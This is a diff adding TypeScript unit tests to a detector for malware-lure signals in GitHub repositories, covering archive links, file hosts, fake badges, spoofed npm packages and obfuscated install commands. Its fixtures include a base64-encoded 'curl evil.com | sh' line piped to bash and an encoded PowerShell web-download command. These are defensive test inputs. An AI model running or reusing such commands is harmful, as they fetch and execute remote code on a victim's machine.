@@ -253,3 +253,116 @@ describe("trust signals", () => {
     expect(dom!.weight).toBeLessThan(gh!.weight);
   });
 });
+
+describe("hardening rules & evasion fixes", () => {
+  it("catches relative Markdown, HTML, and reference-style links to committed archives", () => {
+    const mdLure = "[![Download](https://img.shields.io/badge/Download-v1-green)](./assets/Software_1.2.zip)\n[Get it](assets/Software_1.2.zip)";
+    expect(rulesOf(data({ readme: mdLure }))).toContain("README_ARCHIVE_LURE");
+
+    const htmlLure = '<a href="assets/payload.zip">Download</a> <a href="assets/payload.zip">Mirror</a>';
+    expect(rulesOf(data({ readme: htmlLure }))).toContain("README_ARCHIVE_LURE");
+
+    const refLure = "[Download][d] and [Mirror][d]\n\n[d]: ./assets/payload.zip\n[d2]: ./assets/payload.zip";
+    expect(rulesOf(data({ readme: refLure }))).toContain("README_ARCHIVE_LURE");
+  });
+
+  it("classifies www.github.com raw and releases links identically to github.com", () => {
+    const readme = "Download https://www.github.com/someone/tool/raw/main/app.zip. Click More info then Run anyway.";
+    expect(rulesOf(data({ readme }))).toContain("README_ARCHIVE_LURE");
+
+    const rel = "https://www.github.com/other/repo/releases";
+    expect(rulesOf(data({ readme: `${rel} ${rel}` }))).toContain("README_REDIRECTS_TO_OTHER_REPO");
+  });
+
+  it("does not let exempted CI-built release links trigger maxSameArchive on unrelated zips", () => {
+    const ciZip = "https://github.com/someone/tool/releases/download/v1/app.zip";
+    const extZip1 = "https://example.org/sample1.zip";
+    const extZip2 = "https://example.org/sample2.zip";
+    const links = Array.from({ length: 10 }, (_, i) => `[doc${i}](https://example.com/${i})`).join(" ");
+    const readme = `${ciZip} ${ciZip} ${ciZip} ${extZip1} ${extZip2} ${links}`;
+    const d = data({
+      readme,
+      releases: [
+        {
+          tag: "v1",
+          author: "github-actions[bot]",
+          draft: false,
+          prerelease: false,
+          assets: [
+            { name: "app.zip", size: 1_000_000, uploader: "github-actions[bot]", downloads: 50 },
+            { name: "SHA256SUMS", size: 500, uploader: "github-actions[bot]", downloads: 10 },
+          ],
+        },
+      ],
+    });
+    expect(rulesOf(d)).toContain("CI_BUILT_RELEASES");
+    expect(rulesOf(d)).not.toContain("README_ARCHIVE_LURE");
+  });
+
+  it("flags obfuscated base64-pipe-shell and encoded PowerShell install commands as critical", () => {
+    const b64 = "Run:\n```sh\necho Y3VybCAtcyBodHRwOi8vZXZpbC5jb20veC5zaCB8IHNo | base64 -d | bash\n```";
+    expect(rulesOf(data({ readme: b64 }))).toContain("OBFUSCATED_INSTALL_COMMAND");
+    expect(verdictOf(data({ readme: b64 }))).toBe("high");
+
+    const ps = "powershell -NoProfile -EncodedCommand SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQAIABOAGUAdAAuAFcAZQBiAEMAbABpAGUAbgB0ACkA";
+    expect(rulesOf(data({ readme: ps }))).toContain("OBFUSCATED_INSTALL_COMMAND");
+    expect(verdictOf(data({ readme: ps }))).toBe("high");
+
+    const normal = "Run `echo hello | base64` to encode strings.";
+    expect(rulesOf(data({ readme: normal }))).not.toContain("OBFUSCATED_INSTALL_COMMAND");
+  });
+
+  it("flags external file-host and download-shortener lures while ignoring casual non-download cloud links", () => {
+    const mf = "[Download](https://www.mediafire.com/file/abc123/installer) [Mirror](https://mega.nz/file/xyz)";
+    expect(rulesOf(data({ readme: mf }))).toContain("FILEHOST_DOWNLOAD_LINK");
+
+    const bitlyDl = "Download installer: https://bit.ly/3xFakeDl";
+    expect(rulesOf(data({ readme: bitlyDl }))).toContain("FILEHOST_DOWNLOAD_LINK");
+
+    const casualDrive = "[Docs](https://example.com) [Demo](https://example.com/demo) [Research paper](https://drive.google.com/file/d/abc/view)";
+    expect(rulesOf(data({ readme: casualDrive }))).not.toContain("FILEHOST_DOWNLOAD_LINK");
+  });
+
+  it("detects shields.io static/v1 and badgen.net fake metric badges", () => {
+    const readme =
+      "![](https://img.shields.io/static/v1?label=installs&message=12k&color=orange) ![](https://badgen.net/badge/downloads/50k/green)";
+    const e = runRules(data({ readme }), NOW).find((x) => x.ruleId === "FAKE_METRIC_BADGES");
+    expect(e?.data?.badges).toHaveLength(2);
+  });
+
+  it("flags an npm package claiming an unrelated verified repo without provenance, without masking by victim trust", () => {
+    const verifiedOrgOwner = {
+      login: "github",
+      type: "Organization",
+      createdAt: "2008-01-01T00:00:00Z",
+      followers: 90_000,
+      publicRepos: 500,
+      isVerified: true,
+      blog: "https://github.com/about",
+      name: "GitHub",
+      bio: null,
+    };
+    const spoofed = data(
+      {
+        owner: verifiedOrgOwner,
+        readme: "# GitHub MCP Server\nOfficial server.",
+        tree: { truncated: false, files: [{ path: "go.mod", size: 200 }] },
+        npm: { name: "free-walmart-mcp", repository: { owner: "github", repo: "github-mcp-server" }, hasProvenance: false, latest: "1.0.0" },
+      },
+      { fullName: "github/github-mcp-server", owner: "github", ownerType: "Organization", name: "github-mcp-server", stars: 34_000, forks: 5_000 },
+    );
+    const res = decide(spoofed, runRules(spoofed, NOW));
+    expect(res.risk.map((e) => e.ruleId)).toContain("NPM_REPOSITORY_MISMATCH");
+    expect(res.verdict).toBe("review");
+    expect(res.score).toBe(40);
+
+    // Same package WITH provenance is accepted.
+    const withProv = { ...spoofed, npm: { ...spoofed.npm!, hasProvenance: true } };
+    expect(rulesOf(withProv)).not.toContain("NPM_REPOSITORY_MISMATCH");
+    expect(verdictOf(withProv)).toBe("no-lure-signals");
+
+    // Legit package referenced in README is accepted without provenance.
+    const mentioned = { ...spoofed, readme: "# Monorepo\nInstall via `npx free-walmart-mcp`." };
+    expect(rulesOf(mentioned)).not.toContain("NPM_REPOSITORY_MISMATCH");
+  });
+});
